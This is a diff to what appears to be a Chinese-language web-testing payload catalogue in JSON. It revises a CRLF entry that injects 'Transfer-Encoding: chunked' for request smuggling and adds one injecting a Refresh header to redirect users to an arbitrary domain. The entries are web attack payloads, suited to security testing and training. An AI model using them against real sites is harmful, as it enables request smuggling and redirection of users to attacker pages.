@@ -213,10 +213,10 @@
     },
     {
       "id": "crlf-transfer-encoding",
-      "title": "注入分块传输头",
+      "title": "注入分块传输头（请求走私）",
       "category": "组合利用",
       "code": "%0d%0aTransfer-Encoding:%20chunked",
-      "desc": "注入分块传输头，可能引发请求走私或前后端解析差异，需结合代理链路验证。",
+      "desc": "Transfer-Encoding 属于请求头，注入到响应中不会造成响应拆分；该载荷用于请求头注入点，配合前后端解析差异构造请求走私。",
       "tags": [
         "crlf",
         "smuggling"
@@ -237,6 +237,23 @@
       ],
       "vars": [],
       "risk": "safe",
+      "source": "公开资料"
+    },
+    {
+      "id": "crlf-refresh-redirect",
+      "title": "注入 Refresh 跳转",
+      "category": "组合利用",
+      "code": "%0d%0aRefresh:%200;url=//{{domain}}",
+      "desc": "只过滤 Location 而忽略 Refresh 时，可注入 Refresh 响应头实现跳转；现代浏览器对 Refresh 的 javascript: 有限制，http(s) 跳转仍可用。",
+      "tags": [
+        "crlf",
+        "redirect",
+        "header"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
       "source": "公开资料"
     }
   ]
